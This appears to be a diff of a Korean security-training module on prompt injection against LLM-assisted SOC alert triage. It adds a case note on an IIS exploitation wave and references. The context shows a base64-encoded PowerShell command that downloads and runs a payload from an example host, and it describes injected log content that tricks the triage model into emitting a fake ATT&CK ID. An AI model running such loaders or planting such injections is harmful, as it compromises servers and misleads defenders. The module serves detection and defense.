@@ -236,7 +236,7 @@ SOC가 LLM 경보 요약기와 SOAR 자동 격리를 도입하자, 공격자도 
 - 답을 자유 문장이 아니라 JSON으로 받고, 심각도는 정해진 값(`LOW`~`CRITICAL`)만, 조치는 허용 목록만, ATT&CK ID는 **실제 존재하는 ID 목록**과 대조합니다.
 
 !!! info "원문에서 고친 점: 정규식만으로는 가짜 ATT&CK ID를 못 거릅니다"
-    원문 실습의 검증 정규식 `T\d{4}(\.\d{3})?`는 형식만 봅니다. 실제로 원문 스크립트를 돌려 보면, 속은 모델이 낸 **존재하지 않는 ID `T0000`**도 통과합니다. Lab 5에서는 알려진 기술 ID 목록과 대조하도록 바꿨습니다(실무에서는 MITRE가 배포하는 ATT&CK STIX 데이터로 목록을 만듭니다).
+    원문 실습의 검증 정규식 `T\d{4}(\.\d{3})?`는 형식만 봅니다. 실제로 원문 스크립트를 돌려 보면, 속은 모델이 낸 <strong>존재하지 않는 ID `T0000`</strong>도 통과합니다. Lab 5에서는 알려진 기술 ID 목록과 대조하도록 바꿨습니다(실무에서는 MITRE가 배포하는 ATT&CK STIX 데이터로 목록을 만듭니다).
 
 **⑤ 권한 분리와 결정론적 정책 게이트**
 
@@ -299,6 +299,9 @@ Base64 디코딩은 직접 확인해 볼 수 있습니다.
 python3 -c "import base64;print(base64.b64decode('SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADcANwAvAHAAYQB5AGwAbwBhAGQALgBwAHMAMQAnACkA').decode('utf-16-le'))"
 # IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.77/payload.ps1')
 ```
+
+!!! example "실제로 이런 모습이었습니다: NemesIIS (2026년 12월)"
+    이 로그는 가상 예시지만, 같은 달 실제로 일어난 일과 거의 같습니다. IIS 취약점 **NemesIIS**(CVE-2026-142748)가 공개 몇 시간 만에 악용되면서, 전 세계 IIS 서버에서 `w3wp.exe`가 `cmd.exe`·`whoami.exe`를 띄우고 PowerShell 로더로 추가 도구를 내려받는 장면이 관찰됐습니다([Module 1 사례 연구](module-1.md#nemesiis), [Module 3 계보](module-3.md#nemesiis-lineage)). 공격 요청이 들어온 IIS 로그에도 이 모듈과 이어지는 단서가 있었습니다. 요청 경로에 <strong>U+201D(오른쪽 큰따옴표)</strong>와 **U+2028(줄 구분 문자)** 같은 특이한 유니코드 문자가 들어 있었습니다. 2.2절에서 본 것처럼, 로그를 AI에게 넘기기 전 정규화와 비ASCII 문자 경고가 탐지에도 도움이 되는 이유입니다.
 
 ### 4.2. Splunk SPL ① — 로그 속 프롬프트 인젝션 시도 헌팅 { #spl-injection }
 
@@ -792,3 +795,4 @@ python3 lab5_secure_soc_triage.py
 - [Unicode Technical Standard #39 — Unicode Security Mechanisms (confusables)](https://www.unicode.org/reports/tr39/)
 - [Sigma — Modifiers specification](https://sigmahq.io/docs/basics/modifiers.html)
 - [Splunk Docs — Evaluation functions (urldecode, match)](https://docs.splunk.com/Documentation/Splunk/latest/SearchReference/CommonEvalFunctions)
+- [Huntress — Exploitation of NemesIIS (CVE-2026-142748) Targets IIS Servers Running ASP.NET](https://huntress.com/blog/nemesiis-exploitation-iis-aspnet)
